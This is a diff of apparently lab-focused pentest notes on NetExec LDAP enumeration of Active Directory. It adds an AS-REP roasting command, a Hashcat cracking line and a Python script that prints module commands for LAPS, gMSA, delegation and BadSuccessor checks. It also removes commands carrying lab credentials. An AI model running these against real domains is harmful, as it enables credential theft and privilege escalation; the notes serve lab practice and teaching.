@@ -255,69 +255,88 @@ LDAP        10.10.11.35     389    CICADA-DC        emily.oscars                
 ./nxc ldap 10.10.11.35 -d cicada.htb --dns-server 10.10.11.35 -u 'CICADA\michael.wrightson' -p 'Cicada$M6Corpb*@Lp#nZp!8' --bloodhound
 ```
 
-### LDAP Modules Used in Delegate
+### LDAP AS-REP roasting with known usernames
 
-Each command uses the target and credentials from the Delegate notes.
-
-* `get-desc-users` - Lists user account `description` fields.
+When you have candidate domain usernames, `--asreproast` can request AS-REP material without a password for accounts that do not require Kerberos pre-authentication. The observed command supplied two usernames, an empty password, and an output file:
 
 ```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M get-desc-users
+nxc ldap DC_FQDN -u USER1 USER2 -p '' --asreproast asrep.txt
 ```
 
-* `get-info-users` - Lists user account `info` fields, which can contain credentials.
+The useful result was a Hashcat-ready AS-REP line for one of those users:
+
+```text
+LDAP  DC_IP  389  DC  $krb5asrep$23$USER1@DOMAIN:CHECKSUM$ENCRYPTED_DATA
+```
+
+The observed hash was cracked with Hashcat mode `18200`:
 
 ```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M get-info-users
+hashcat -a0 -m 18200 'FULL_ASREP_HASH' /opt/rockyou.txt
 ```
 
-* `groupmembership` - Shows the groups to which `A.Briggs` belongs.
+### LDAP enumeration command generator
 
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M groupmembership -o user='A.Briggs'
+This helper prints NetExec LDAP enumeration commands for a target and account; it does not run them. Save it as `nxc_ldap_enum.py` and run `python3 nxc_ldap_enum.py DC_FQDN USER PASSWORD_OR_HASH`. A 32-character third argument selects `-H` for an NT hash, the literal `k` selects `-k --use-kcache`, and any other value selects `-p` for a password. The hash selection is based only on length. The generated commands use one thread (`-t 1`).
+
+```python
+#!/usr/bin/python3
+import sys
+
+def gen_cmd(target: str, username: str, password: str) -> None:
+    print(f"TARGET={target}")
+    print(f"USER={username}")
+    print(f"PASS='{password}'")
+
+    modules = ["get-desc-users", "get-info-users", f"groupmembership -o user='{username}'", "maq", "daclread", "badsuccessor", "adcs", "laps", "pre2k", "get-network"]
+    non_modules = ["--gmsa", "--find-delegation"]
+
+    password_command_base = f"nxc ldap $TARGET -u $USER -p $PASS -t 1 "
+    hash_command_base = f"nxc ldap $TARGET -u $USER -H $PASS -t 1 "
+    kerberos_base = f"nxc ldap $TARGET -u $USER -t 1 -k --use-kcache "
+    if len(password) == 32:
+        for module in modules:
+            print(hash_command_base + "-M " + module)
+        for non_mod in non_modules:
+            print(hash_command_base + non_mod)
+    elif password == "k":
+        for module in modules:
+            print(kerberos_base + "-M " + module)
+        for non_mod in non_modules:
+            print(kerberos_base + non_mod)
+    else:
+        for module in modules:
+            print(password_command_base + "-M " + module)
+        for non_mod in non_modules:
+            print(password_command_base + non_mod)
+
+def main():
+    if len(sys.argv) <= 3:
+        print(f"{sys.argv[0]} <target> <username> <password || hash>")
+        return
+    gen_cmd(sys.argv[1], sys.argv[2], sys.argv[3])
+
+main()
 ```
 
-* `maq` - Reads the domain's MachineAccountQuota value.
+`-M` invokes a module; `-o` supplies a module option. The two long flags are built-in LDAP options rather than modules.
 
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M maq
-```
+| Module or option | Purpose |
+| --- | --- |
+| `get-desc-users` | List user account `description` fields. |
+| `get-info-users` | List user account `info` fields, which may contain operational notes or credentials. |
+| `groupmembership -o user='USER'` | Show the specified user's group memberships. |
+| `maq` | Read the domain's MachineAccountQuota value. |
+| `daclread` | Read access control entries on Active Directory objects. |
+| `badsuccessor` | Check DC support and OU permissions relevant to dMSA BadSuccessor abuse. |
+| `adcs` | Find AD CS enrollment services and certificate template names. |
+| `laps` | Retrieve LAPS passwords readable by the authenticated account. |
+| `pre2k` | Find pre-created computer accounts and attempt to obtain their TGTs. |
+| `get-network` | Query Active Directory DNS records and associated IP addresses. |
+| `--gmsa` | Enumerate gMSA accounts, permitted password readers, and password-derived keys when readable. |
+| `--find-delegation` | List accounts configured for unconstrained, constrained, or resource-based constrained delegation. |
 
-* `daclread` - Reads access control entries on Active Directory objects.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M daclread
-```
-
-* `badsuccessor` - Checks for a Windows Server 2025 DC and OU permissions relevant to the dMSA BadSuccessor path.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M badsuccessor
-```
-
-* `adcs` - Finds AD CS enrollment services and certificate template names.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M adcs
-```
-
-* `laps` - Retrieves LAPS passwords readable by the authenticated account.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M laps
-```
-
-* `pre2k` - Finds pre-created computer accounts and attempts to obtain their TGTs.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M pre2k
-```
-
-* `get-network` - Queries Active Directory DNS records and their associated IP addresses.
-
-```bash
-nxc ldap delegate.vl -u A.Briggs -p 'P4ssw0rd1#123' -t 1 -M get-network
-```
+See the [NetExec LDAP implementation](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/protocols/ldap.py) for `--gmsa` and the [NetExec delegation guide](https://www.netexec.wiki/ldap-protocol/find-misconfigured-delegation) for `--find-delegation`.
 
 ### SMB Modules Used in Delegate
 
